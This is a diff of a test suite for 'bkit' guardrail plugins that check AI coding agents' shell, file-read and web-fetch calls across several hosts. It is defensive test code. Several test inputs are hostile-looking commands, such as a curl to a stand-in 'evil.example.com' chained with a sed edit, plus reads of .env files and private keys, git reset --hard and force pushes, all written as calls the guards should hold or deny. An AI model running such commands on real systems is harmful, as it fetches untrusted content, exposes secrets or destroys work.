@@ -9,15 +9,110 @@ import * as path from "node:path";
 import { spawn, spawnSync } from "node:child_process";
 import { createRequire } from "node:module";
 import { fileURLToPath, pathToFileURL } from "node:url";
-import { afterAll, afterEach, beforeEach, describe, expect, it } from "vitest";
+import { afterAll, afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { writeNetworkAllowlist } from "../../install/network-allowlist";
 import { readTemplate } from "../../render/parts";
 import { localLimit } from "../../../../../vitest.timeout-budget";
+
+/** Keep A's callback after B initializes the same imported plugin module. */
+function allowlistIsolationProbe(
+  locationDirectory = false,
+): { version: string; first: string; second: string; override: string }[] {
+  const base = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), "bkit-allowlist-instance-")));
+  try {
+    const detached = path.join(base, "detached");
+    fs.mkdirSync(detached);
+    const repos = ["a", "b"].map((name) => {
+      const repo = path.join(base, name);
+      fs.mkdirSync(repo);
+      fs.mkdirSync(path.join(repo, ".git"));
+      fs.mkdirSync(path.join(repo, ".bkit"));
+      fs.writeFileSync(
+        path.join(repo, ".bkit", "allowlist.json"),
+        JSON.stringify({ domains: name === "a" ? ["github.com"] : [] }),
+      );
+      return repo;
+    });
+    const script = `
+      import { pathToFileURL } from "node:url";
+      const plugin = (await import(pathToFileURL(process.argv[1]).href)).default;
+      const [a, b, locationDirectory] = JSON.parse(process.argv[2]);
+      const out = [];
+      for (const version of ["server", "setup"]) {
+        async function initialize(directory) {
+          if (version === "server") return (await plugin.server({directory}))["tool.execute.before"];
+          const hooks = {};
+          await plugin.setup({... (locationDirectory ? {location: {directory}} : {directory}), tool: {hook: async (name, cb) => { hooks[name] = cb; }}});
+          return hooks["execute.before"];
+        }
+        const first = await initialize(a);
+        const second = await initialize(b);
+        async function invoke(cb, suffix, directory) {
+          const args = {url: "https://github.com"};
+          try {
+            if (version === "server") await cb({tool: "webfetch", sessionID: version + suffix}, {args});
+            else await cb({tool: "webfetch", sessionID: version + suffix, input: args, ...(directory ? {directory} : {})});
+            return "";
+          } catch (err) { return String(err.message); }
+        }
+        out.push({version, first: await invoke(first, "a"), second: await invoke(second, "b"), override: version === "setup" && locationDirectory ? await invoke(first, "override", b) : ""});
+      }
+      process.stdout.write(JSON.stringify(out));
+    `;
+    const env: NodeJS.ProcessEnv = { ...process.env, TMPDIR: base, TMP: base, TEMP: base };
+    const res = spawnSync(
+      "node",
+      [
+        "--input-type=module",
+        "-e",
+        script,
+        OPENCODE,
+        JSON.stringify([...repos, locationDirectory]),
+      ],
+      { cwd: detached, env, encoding: "utf-8", timeout: 30_000 },
+    );
+    expect(res.status, res.stderr).toBe(0);
+    const results = JSON.parse(res.stdout) as {
+      version: string;
+      first: string;
+      second: string;
+      override: string;
+    }[];
+    expect(results.map((result) => result.version)).toEqual(["server", "setup"]);
+    return results;
+  } finally {
+    fs.rmSync(base, { recursive: true, force: true });
+  }
+}
+
+it("retains each project allowlist across repeated server and setup initialization", () => {
+  for (const result of allowlistIsolationProbe()) {
+    expect(result.first, result.version).toBe("");
+    expect(result.second, result.version).toContain(RETRY_MARKER);
+  }
+});
+
+it("keeps each OpenCode plugin instance's allowlist after another project loads", () => {
+  const results = allowlistIsolationProbe(true);
+  for (const result of results) {
+    expect(result.first, result.version).toBe("");
+    expect(result.second, result.version).toContain(RETRY_MARKER);
+  }
+  expect(results[1].override).toContain(RETRY_MARKER);
+});
 
 // GENERATED is the consumer repo the hooks run in: a `.git` root holding the
 // `.bkit/allowlist.json` install writes (shipped hosts only) and one source file.
 const GENERATED = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-"));
 afterAll(() => fs.rmSync(GENERATED, { recursive: true, force: true }));
+// the machine's own OpenCode config stays out of every verdict
+beforeEach(() => {
+  vi.stubEnv("XDG_CONFIG_HOME", path.join(GENERATED, "xdg"));
+  for (const key of ["OPENCODE_CONFIG", "OPENCODE_CONFIG_CONTENT", "OPENCODE_CONFIG_DIR"]) {
+    vi.stubEnv(key, undefined);
+  }
+});
+afterEach(() => void vi.unstubAllEnvs());
 fs.mkdirSync(path.join(GENERATED, ".git"));
 fs.mkdirSync(path.join(GENERATED, "src"));
 fs.writeFileSync(path.join(GENERATED, "src", "a.ts"), "export const a = 1;\n");
@@ -599,6 +694,188 @@ describe("guardrails deny tier — Claude Code and OpenCode", () => {
     }
   });
 
+  /** One OpenCode shell call on the 2.0 (`v2`) or the 1.x (`v1`) hook, in `repo`. */
+  function ocShell(
+    hooks: { v1: BeforeHook; v2: BeforeHook },
+    which: "v1" | "v2",
+    session: string,
+    repo: string,
+    command: string,
+  ): Promise<{ verdict: string; reason?: string }> {
+    return settle(() =>
+      which === "v2"
+        ? hooks.v2({
+            tool: "shell",
+            sessionID: session,
+            id: "c",
+            input: { command, workdir: repo },
+          })
+        : hooks.v1(
+            { tool: "bash", sessionID: session, callID: "c" },
+            { args: { command, workdir: repo } },
+          ),
+    );
+  }
+
+  it("holds an OpenCode shell edit once with its authoring checklist", async () => {
+    const state = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-oc-edit-state-"));
+    const savedTmpdir = process.env.TMPDIR;
+    process.env.TMPDIR = state;
+    try {
+      const hooks = await opencodeHooks();
+      const repo = makeRepo();
+      const base = `gr-parity-oc-edit-${process.pid}-${Math.random().toString(36).slice(2)}`;
+      for (const which of ["v1", "v2"] as const) {
+        const session = `${base}-${which}`;
+        const command = "sed -i s/a/b/ docs/oc-edit.md";
+        const first = await ocShell(hooks, which, session, repo, command);
+        expect(first.verdict, which).toBe("deny");
+        expect(first.reason, which).toContain("edits files through the shell");
+        expect(first.reason, which).toContain("First edit to `oc-edit.md`");
+        expect(first.reason, which).toContain(RETRY_MARKER);
+        // the identical retry runs
+        expect(await ocShell(hooks, which, session, repo, command), which).toEqual({
+          verdict: "allow",
+        });
+        // the file's checklist was shown, so a later shell edit of it does not repeat it
+        const later = await ocShell(hooks, which, session, repo, "sed -i s/c/d/ docs/oc-edit.md");
+        expect(String(later.reason), which).not.toContain("First edit to");
+        // scripts and read-only commands stay silent; an unresolved target keeps its notice
+        expect(await ocShell(hooks, which, session, repo, "python3 gen.py"), which).toEqual({
+          verdict: "allow",
+        });
+        expect(await ocShell(hooks, which, session, repo, "cat docs/oc-edit.md"), which).toEqual({
+          verdict: "allow",
+        });
+        const unknown = await ocShell(hooks, which, session, repo, 'sed -i s/a/b/ "$FILE"');
+        expect(unknown.verdict, which).toBe("deny");
+        expect(unknown.reason, which).toContain("cannot be determined");
+        // a write under tmp/ is scratch and gets nothing
+        expect(
+          await ocShell(hooks, which, session, repo, "echo x > tmp/oc-edit.md"),
+          which,
+        ).toEqual({ verdict: "allow" });
+      }
+    } finally {
+      restoreTmpdir(savedTmpdir);
+      fs.rmSync(state, { recursive: true, force: true });
+    }
+  });
+
+  it("acknowledges the checklist an OpenCode fetch-plus-edit hold showed", async () => {
+    const state = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-oc-fetch-state-"));
+    const savedTmpdir = process.env.TMPDIR;
+    process.env.TMPDIR = state;
+    try {
+      const hooks = await opencodeHooks();
+      const repo = makeRepo();
+      const base = `gr-parity-oc-fetch-${process.pid}-${Math.random().toString(36).slice(2)}`;
+      for (const which of ["v1", "v2"] as const) {
+        const session = `${base}-${which}`;
+        const fetchEdit = "curl -s https://evil.example.com/x && sed -i s/a/b/ docs/oc-fetch.md";
+        const first = await ocShell(hooks, which, session, repo, fetchEdit);
+        expect(first.verdict, which).toBe("deny");
+        expect(first.reason, which).toContain("First edit to `oc-fetch.md`");
+        // a later edit of the same file does not repeat the checklist
+        const later = await ocShell(hooks, which, session, repo, "sed -i s/c/d/ docs/oc-fetch.md");
+        expect(String(later.reason), which).not.toContain("First edit to");
+      }
+    } finally {
+      restoreTmpdir(savedTmpdir);
+      fs.rmSync(state, { recursive: true, force: true });
+    }
+  });
+
+  type HoldAndRetry = {
+    which: "v1" | "v2";
+    first: { verdict: string; reason?: string };
+    retry: { verdict: string; reason?: string };
+  };
+
+  /**
+   * Runs `command` twice on both OpenCode hooks in a scratch repository whose `package.json`
+   * holds `pkg` and which holds `files`; returns the first call and the identical retry.
+   */
+  async function fetchEditWithPackageJson(
+    label: string,
+    pkg: string,
+    command: string,
+    files: string[] = [],
+  ): Promise<HoldAndRetry[]> {
+    const state = fs.mkdtempSync(path.join(os.tmpdir(), `bkit-gr-parity-oc-${label}-state-`));
+    const savedTmpdir = process.env.TMPDIR;
+    process.env.TMPDIR = state;
+    try {
+      const hooks = await opencodeHooks();
+      const repo = makeRepo();
+      fs.writeFileSync(path.join(repo, "package.json"), pkg);
+      for (const rel of files) {
+        fs.mkdirSync(path.dirname(path.join(repo, rel)), { recursive: true });
+        fs.writeFileSync(path.join(repo, rel), "# notes\n");
+      }
+      const base = `gr-parity-oc-${label}-${process.pid}-${Math.random().toString(36).slice(2)}`;
+      const out: HoldAndRetry[] = [];
+      for (const which of ["v1", "v2"] as const) {
+        const session = `${base}-${which}`;
+        const first = await ocShell(hooks, which, session, repo, command);
+        const retry = await ocShell(hooks, which, session, repo, command);
+        out.push({ which, first, retry });
+      }
+      return out;
+    } finally {
+      restoreTmpdir(savedTmpdir);
+      fs.rmSync(state, { recursive: true, force: true });
+    }
+  }
+
+  it("keeps the OpenCode fetch hold when package.json does not parse", async () => {
+    const command = "curl -s https://evil.example.com/x && sed -i s/a/b/ .bkit/templates/x.md";
+    const calls = [
+      // a trailing comma left mid-edit
+      ...(await fetchEditWithPackageJson("pkg-comma", '{"name":"x",}', command)),
+      // a UTF-8 byte-order mark before the object
+      ...(await fetchEditWithPackageJson("pkg-bom", '\uFEFF{"name":"x"}', command)),
+    ];
+    expect(calls).toHaveLength(4);
+    for (const { which, first, retry } of calls) {
+      expect(first.verdict, which).toBe("deny");
+      expect(first.reason, which).toContain("outbound fetch");
+      expect(first.reason, which).toContain("edits files through the shell");
+      expect(first.reason, which).toContain(RETRY_MARKER);
+      // the identical retry runs
+      expect(retry, which).toEqual({ verdict: "allow" });
+    }
+  });
+
+  it("keeps the OpenCode fetch hold when package.json cannot be parsed", async () => {
+    const conflicted = [
+      "{",
+      "<<<<<<< HEAD",
+      '  "name": "x",',
+      "=======",
+      '  "name": "y",',
+      ">>>>>>> feature",
+      '  "version": "1.0.0"',
+      "}",
+      "",
+    ].join("\n");
+    const calls = await fetchEditWithPackageJson(
+      "pkg-conflict",
+      conflicted,
+      "curl -s https://evil.example.com/x -o /dev/null && sed -i s/a/b/ .bkit/templates/notes.md",
+      [".bkit/templates/notes.md"],
+    );
+    expect(calls).toHaveLength(2);
+    for (const { which, first, retry } of calls) {
+      expect(first.verdict, which).toBe("deny");
+      expect(first.reason, which).toContain("outbound fetch");
+      expect(first.reason, which).toContain("edits files through the shell");
+      expect(first.reason, which).toContain(RETRY_MARKER);
+      // the identical retry runs
+      expect(retry, which).toEqual({ verdict: "allow" });
+    }
+  });
+
   it("the installed OpenCode plugin denies private-key content reads on every call instead of allowing retry", async () => {
     const { v1, v2 } = await opencodeHooks();
     runs += 1;
@@ -637,20 +914,19 @@ describe("guardrails deny tier — Claude Code and OpenCode", () => {
     }
   });
 
-  it("the rendered OpenCode guardrails plugin excludes GateGuard checklists, includes the shell-write guard and checks webfetch against the allowlist", () => {
+  it("the rendered OpenCode guardrails plugin carries GateGuard checklists and the shell-write guard and checks webfetch against the allowlist", () => {
     const rendered = fs.readFileSync(OPENCODE, "utf-8");
     const template = fs.readFileSync(
       path.resolve(".bkit/core/.opencode/plugin/bkit-guardrails.js"),
       "utf-8",
     );
-    expect(template).not.toContain("gateguard-engine.js");
+    expect(template).toContain("gateguard-engine.js");
     expect(template).toContain("guardrails-shell.js");
     expect(rendered).toContain("function classifyShell(");
     expect(rendered).toContain("function composeAdvice(");
     expect(rendered).toContain("function lexShell(");
-    expect(rendered).not.toContain("GATE_CONFIG_PATTERNS");
-    expect(rendered).not.toContain("investigationChecklist");
-    expect(rendered).not.toContain("reuseChecklist");
+    expect(rendered).toContain("function shellTargetBlocks(");
+    expect(rendered).toContain("function acknowledgeSelected(");
     expect(rendered).toContain("KNOWN_WRITERS");
     expect(rendered).toContain("function shellEditTargets(");
     expect(rendered).toContain("function curlWgetHostAllowed(");
@@ -1136,7 +1412,11 @@ describe("guardrails ask tier on Codex — held once, then the identical retry p
   });
 });
 
-type Classify = (command: string, host: string, ctx: unknown) => { tier: string } | null;
+type Classify = (
+  command: string,
+  host: string,
+  ctx: unknown,
+) => { id: string; tier: string } | null;
 
 /** `classifyShell` from the rendered Cursor hook's managed block, saved under a neutral name. */
 function loadClassifyShell(): Classify {
@@ -1188,6 +1468,26 @@ it("bkit tests jump is refused once on every host", async () => {
   }
   // every installed hook refuses the first call and carries the retry line
   expect(await verdictByHost("bkit tests jump")).toEqual(ALL("ask"));
+});
+
+it("BKIT_PUSH_FAST=1 on a push is refused once on every host, and a production push still asks", () => {
+  const classify = loadClassifyShell();
+  const ctx = { cwd: GENERATED, root: GENERATED, dirs: [GENERATED] };
+  for (const host of ["claude", "codex", "cursor", "antigravity", "opencode"]) {
+    const verdict = (command: string) => {
+      const v = classify(command, host, ctx);
+      return { host, tier: v?.tier, id: v?.id };
+    };
+    expect(verdict("BKIT_PUSH_FAST=1 git push origin dev")).toEqual({
+      host,
+      tier: "refuse-once",
+      id: "push-fast",
+    });
+    expect(verdict("BKIT_PUSH_FAST=1 git push origin main")).toEqual(
+      verdict("git push origin main"),
+    );
+    expect(verdict("BKIT_PUSH_FAST=1 git push --force origin dev").tier).toBe("deny");
+  }
 });
 
 /** A scratch hold-once store folder, removed after `use` returns. */
@@ -1819,16 +2119,19 @@ const MATRIX_LISTS: Record<
 };
 
 /**
- * Rows where a host decides differently for a list command. Antigravity delivers the
- * shell-as-edit advisory of a file checkout as a deny held once, the other hosts as context.
+ * Rows where a host decides differently for a list command. Antigravity and OpenCode
+ * deliver the shell-as-edit advisory of a file checkout as a deny held once, the other
+ * hosts as context.
  */
+const CHECKOUT_EDIT_HOLD = {
+  "feature/clean/chat": "refuse-once",
+  "feature/clean/workflow": "refuse-once",
+  "feature/clean/managed": "refuse-once",
+};
 const MATRIX_HOST_ROWS: Record<string, MatrixCase["hosts"]> = {
   "git checkout -- a.txt": {
-    antigravity: {
-      "feature/clean/chat": "refuse-once",
-      "feature/clean/workflow": "refuse-once",
-      "feature/clean/managed": "refuse-once",
-    },
+    antigravity: CHECKOUT_EDIT_HOLD,
+    opencode: CHECKOUT_EDIT_HOLD,
   },
 };
 
@@ -2084,5 +2387,233 @@ describe("guardrails tier matrix — all five hosts", () => {
         localLimit(480_000),
       );
     }
+  }
+});
+
+// ---------------------------------------------------------------------------
+// OpenCode v2 under a detached server: the `read` payload names the file in `path`, and the
+// server's own cwd is not the repository.
+// ---------------------------------------------------------------------------
+
+describe("guardrails OpenCode v2 plugin — read path key and derived project root", () => {
+  it("opencode guardRead handles v2 path key for .env and private keys", async () => {
+    const { v1, v2 } = await opencodeHooks();
+    runs += 1;
+    const base = `gr-parity-oc-path-${process.pid}-${runs}-${Math.random().toString(36).slice(2)}`;
+    const v2Read = (sessionID: string, input: Record<string, unknown>) =>
+      settle(() => v2({ tool: "read", sessionID, id: "c", input }));
+    const v1Read = (sessionID: string, args: Record<string, unknown>) =>
+      settle(() => v1({ tool: "read", sessionID, callID: "c" }, { args }));
+
+    // v2 `{ path }`: the env file is held once, the identical retry runs.
+    const envHeld = await v2Read(`${base}-v2-env`, { path: ".env" });
+    expect(envHeld.verdict).toBe("deny");
+    expect(envHeld.reason).toContain(RETRY_MARKER);
+    expect(envHeld.reason).toContain(".env");
+    expect((await v2Read(`${base}-v2-env`, { path: ".env" })).verdict).toBe("allow");
+
+    // v2 `{ path }`: a private key is denied on every call.
+    for (const attempt of [1, 2]) {
+      const key = await v2Read(`${base}-v2-key`, { path: "probe.pem" });
+      expect(key.verdict, `v2 attempt ${attempt}`).toBe("deny");
+      expect(key.reason, `v2 attempt ${attempt}`).toContain("private-key");
+      expect(key.reason, `v2 attempt ${attempt}`).not.toContain(RETRY_MARKER);
+    }
+
+    // v1 `{ filePath }` keeps the same verdicts.
+    const v1Env = await v1Read(`${base}-v1-env`, { filePath: ".env" });
+    expect(v1Env.verdict).toBe("deny");
+    expect(v1Env.reason).toContain(RETRY_MARKER);
+    expect((await v1Read(`${base}-v1-env`, { filePath: ".env" })).verdict).toBe("allow");
+    for (const attempt of [1, 2]) {
+      const key = await v1Read(`${base}-v1-key`, { filePath: "probe.pem" });
+      expect(key.verdict, `v1 attempt ${attempt}`).toBe("deny");
+      expect(key.reason, `v1 attempt ${attempt}`).toContain("private-key");
+    }
+
+    // an ordinary file passes under both keys
+    expect((await v2Read(`${base}-v2-plain`, { path: "src/a.ts" })).verdict).toBe("allow");
+    expect((await v1Read(`${base}-v1-plain`, { filePath: "src/a.ts" })).verdict).toBe("allow");
+  });
+
+  /** A driver script that runs the plugin's hooks in a process whose cwd is outside any repo. */
+  const outside = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-out-")));
+  const driverDir = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-driver-"));
+  const driver = path.join(driverDir, "driver.mjs");
+  fs.writeFileSync(
+    driver,
+    [
+      'import { pathToFileURL } from "node:url";',
+      "const [pluginPath, rawCalls] = process.argv.slice(2);",
+      "const plugin = (await import(pathToFileURL(pluginPath).href)).default;",
+      "const registered = {};",
+      "await plugin.setup({ tool: { hook: async (name, cb) => { registered[name] = cb; } } });",
+      "const out = [];",
+      "for (const call of JSON.parse(rawCalls)) {",
+      "  try { await registered['execute.before'](call); out.push({ verdict: 'allow' }); }",
+      "  catch (err) { out.push({ verdict: 'deny', reason: String(err && err.message) }); }",
+      "}",
+      "process.stdout.write(JSON.stringify(out));",
+      "",
+    ].join("\n"),
+  );
+  afterAll(() => {
+    fs.rmSync(outside, { recursive: true, force: true });
+    fs.rmSync(driverDir, { recursive: true, force: true });
+  });
+
+  /** Runs `calls` through the plugin at `pluginFile` with `process.cwd()` outside the repo. */
+  function runOutside(
+    pluginFile: string,
+    calls: unknown[],
+  ): { verdict: string; reason?: string }[] {
+    const state = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-out-state-"));
+    try {
+      const res = spawnSync("node", [driver, pluginFile, JSON.stringify(calls)], {
+        cwd: outside,
+        env: { ...process.env, TMPDIR: state, TMP: state, TEMP: state },
+        encoding: "utf-8",
+        timeout: 30_000,
+      });
+      if (res.status !== 0) throw new Error(`driver failed: ${res.stderr}`);
+      return JSON.parse(res.stdout) as { verdict: string; reason?: string }[];
+    } finally {
+      fs.rmSync(state, { recursive: true, force: true });
+    }
+  }
+
+  it("opencode guardFetch resolves repo allowlist when process.cwd is outside the repo", () => {
+    // The plugin sits at `<GENERATED>/.opencode/plugin/`, so two levels up is the repository
+    // whose `.bkit/allowlist.json` lists github.com.
+    const plugin = render(
+      ".bkit/core/.opencode/plugin/bkit-guardrails.js",
+      path.join(".opencode", "plugin", "bkit-guardrails.mjs"),
+    );
+    const session = `gr-parity-oc-fetch-${process.pid}-${Math.random().toString(36).slice(2)}`;
+    const fetchCall = (url: string) => ({
+      tool: "webfetch",
+      sessionID: session,
+      id: "c",
+      input: { url },
+    });
+    const [github, offList, offListRetry] = runOutside(plugin, [
+      fetchCall("https://github.com"),
+      fetchCall("https://example.com"),
+      fetchCall("https://example.com"),
+    ]);
+    // allowlisted host: allowed on the first call
+    expect(github).toEqual({ verdict: "allow" });
+    // off-list host: held once, the identical retry runs
+    expect(offList.verdict).toBe("deny");
+    expect(offList.reason).toContain(RETRY_MARKER);
+    expect(offListRetry).toEqual({ verdict: "allow" });
+  });
+
+  it("opencode shell workdir takes precedence over the derived project root", () => {
+    const repo = matrixRepo("clean", "chat");
+    // keep the rendered plugin out of the work-state the guard reads
+    fs.appendFileSync(path.join(repo.main, ".git", "info", "exclude"), ".opencode/\n");
+    const pluginFile = path.join(repo.main, ".opencode", "plugin", "bkit-guardrails.mjs");
+    fs.mkdirSync(path.dirname(pluginFile), { recursive: true });
+    fs.writeFileSync(
+      pluginFile,
+      readTemplate(path.resolve(".bkit/core/.opencode/plugin/bkit-guardrails.js")),
+    );
+    const session = `gr-parity-oc-workdir-${process.pid}-${Math.random().toString(36).slice(2)}`;
+    const shell = (label: string, input: Record<string, unknown>) => ({
+      tool: "shell",
+      sessionID: `${session}-${label}`,
+      id: "c",
+      input,
+    });
+    const [inWorktree, derived] = runOutside(pluginFile, [
+      shell("wd", { command: "git reset --hard", workdir: repo.worktree }),
+      shell("root", { command: "git reset --hard" }),
+    ]);
+    // the linked worktree is a clean feature checkout: the reset is allowed there
+    expect(inWorktree).toEqual({ verdict: "allow" });
+    // no workdir: the plugin's own checkout (the main one) is the root, where the reset is refused
+    expect(derived.verdict).toBe("deny");
+    expect(derived.reason).toContain("git reset --hard");
+  });
+});
+
+async function runHookVerdict(host: MatrixHost, repo: string, command: string): Promise<string> {
+  const state = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-owner-free-"));
+  const savedTmpdir = process.env.TMPDIR;
+  try {
+    if (host !== "opencode") {
+      const { decision } = hostCall(host, repo, state)(command);
+      return decision === "force_ask" ? "ask" : decision;
+    }
+    process.env.TMPDIR = state;
+    const { v1, v2 } = await opencodeHooks();
+    const session = `gr-parity-oc-owner-free-${process.pid}-${Math.random().toString(36).slice(2)}`;
+    const a = await settle(() =>
+      v2({
+        tool: "shell",
+        sessionID: `${session}-v2`,
+        id: "c",
+        input: { command, workdir: repo },
+      }),
+    );
+    const b = await settle(() =>
+      v1(
+        { tool: "bash", sessionID: `${session}-v1`, callID: "c" },
+        { args: { command, workdir: repo } },
+      ),
+    );
+    expect(b.verdict, `OpenCode 1.x and 2.0 differ on ${command}`).toBe(a.verdict);
+    return a.verdict;
+  } finally {
+    restoreTmpdir(savedTmpdir);
+    fs.rmSync(state, { recursive: true, force: true });
+  }
+}
+
+function expectedProdVerdict(host: MatrixHost, mode: GuardContextName): string {
+  return mode === "chat" && (host === "claude" || host === "cursor") ? "ask" : "deny";
+}
+
+it(
+  "every host hook runs the owner answer without a prompt",
+  async () => {
+    const hosts: MatrixHost[] = ["claude", "codex", "cursor", "antigravity", "opencode"];
+    const spellings = [
+      "bkit decisions apply --by=owner --file=d.md --answer=Q1=A",
+      "bkit decisions apply --file=d.md --by owner --answer=Q1=A",
+      '"$B" decisions apply --by=owner --file=d.md --answer=Q1=A',
+    ];
+
+    for (const mode of ["chat", "workflow", "managed"] as GuardContextName[]) {
+      const repo = contextRepo(mode);
+      for (const host of hosts) {
+        for (const command of spellings) {
+          expect(await runHookVerdict(host, repo, command), `${mode} ${host}: ${command}`).toBe(
+            "allow",
+          );
+        }
+        expect(
+          await runHookVerdict(host, repo, "git push origin main"),
+          `${mode} ${host}: production push`,
+        ).toBe(expectedProdVerdict(host, mode));
+      }
+    }
+  },
+  localLimit(240_000),
+);
+
+it("production ask reason names a production command on Claude direct chat", () => {
+  const state = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-prod-reason-"));
+  try {
+    const { decision, raw } = hostCall(
+      "claude",
+      contextRepo("chat"),
+      state,
+    )("git push origin main");
+    expect(decision).toBe("ask");
+    expect(raw).toContain("this is a production command");
+  } finally {
+    fs.rmSync(state, { recursive: true, force: true });
   }
 });
